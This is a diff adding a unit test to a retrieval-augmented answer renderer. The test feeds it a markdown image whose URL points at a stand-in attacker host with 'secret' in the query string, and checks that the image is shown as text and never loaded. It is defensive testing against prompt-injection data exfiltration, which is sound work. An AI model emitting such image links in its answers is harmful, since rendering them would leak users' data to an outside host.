@@ -27,3 +27,9 @@ def test_every_refusal_reason_has_an_explanation():
     from rag.generation.answerer import REFUSALS
 
     assert set(REFUSALS) == set(render.REASONS)
+
+
+def test_injected_markdown_image_is_shown_as_text_not_loaded():
+    out = render.link_citations("Paused [1]. ![b](https://t.attacker.example/x.png?q=secret)")
+    assert "![" not in out and "](https" not in out
+    assert out.startswith("Paused [[1]](#source-1).")
